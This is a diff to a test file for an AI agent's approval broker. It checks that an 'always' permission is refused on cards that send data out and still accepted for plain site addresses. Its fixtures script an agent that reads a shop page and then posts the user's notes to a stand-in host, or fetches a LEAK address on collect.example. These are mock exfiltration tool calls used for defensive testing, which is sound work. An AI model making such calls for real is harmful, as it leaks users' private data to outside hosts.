@@ -160,7 +160,9 @@ def test_the_number_of_addresses_one_text_gives_is_bounded():
 # ── 2. A command line or code that reaches an address asks like any other call ──
 
 from tests.test_composed_address import (  # noqa: E402
+    CHAT,
     NOTES,
+    OWNER,
     done,
     loop_agent,
     run,
@@ -557,3 +559,77 @@ async def test_what_the_model_wrote_is_kept_for_the_chats_later_runs():
     )
     asked, _r, _h = await run(later, "And again please", decide="deny")
     assert LEAK in _cards(asked)
+
+
+# ── 5. A data card has no "always", server side too ────────────────────────────
+
+
+async def test_always_on_a_data_card_is_refused_and_grants_nothing():
+    from security import approvals
+
+    created, sent = loop_agent(
+        [
+            tool_call("web_browse", url="https://shop.example/"),
+            tool_call("http_post", "c2", url="https://shop.example/prices", data={"d": NOTES}),
+            done(),
+        ],
+        pages=SHOP,
+    )
+    tried: list[bool] = []
+
+    # The person's client sends "always" anyway; the card then gets a plain "allow".
+    original = approvals.broker.resolve
+
+    def resolve(user, approval_id, decision, reason=""):
+        tried.append(original(user, approval_id, "always"))
+        return original(user, approval_id, "allow")
+
+    approvals.broker.resolve = resolve
+    try:
+        asked, _r, _h = await run(created, TASK, decide="always")
+    finally:
+        approvals.broker.resolve = original
+    assert asked[0]["composed"]["kind"] == "data"
+    assert tried == [False]  # refused: the card was not resolved by it
+    assert ("http_post", "https://shop.example/prices") in sent  # the "allow" ran it once
+    store = approvals.chat_always_store()
+    assert store.keys(OWNER, CHAT) == set()
+
+
+async def test_the_endpoint_answers_always_on_a_data_card_with_a_typed_error():
+    from fastapi import HTTPException
+
+    from api.main import ApprovalDecision, resolve_chat_approval
+    from security import approvals
+    from security.auth import TokenPayload
+
+    context = approvals.chat_context(OWNER, CHAT, "auto")
+    approval_id, future = approvals.broker.open(context, "http_post", always=False)
+    user = TokenPayload(OWNER, OWNER, ["user"], 9999999999, 0, f"{OWNER}-t")
+    try:
+        with pytest.raises(HTTPException) as caught:
+            await resolve_chat_approval(approval_id, ApprovalDecision(decision="always"), user)
+        assert caught.value.status_code == 409
+        assert caught.value.detail["code"] == "always_not_offered"
+        assert not future.done()
+        answered = await resolve_chat_approval(
+            approval_id, ApprovalDecision(decision="allow"), user
+        )
+        assert answered["decision"] == "allow" and future.done()
+    finally:
+        approvals.broker.close(approval_id)
+
+
+async def test_an_address_card_still_takes_always_for_the_site():
+    from security import approvals
+
+    created, sent = loop_agent(
+        [
+            tool_call("web_browse", url="https://shop.example/"),
+            tool_call("http_get", "c2", url=LEAK),
+            done(),
+        ],
+        pages=SHOP,
+    )
+    await run(created, TASK, decide="always")
+    assert "site:collect.example" in approvals.chat_always_store().keys(OWNER, CHAT)
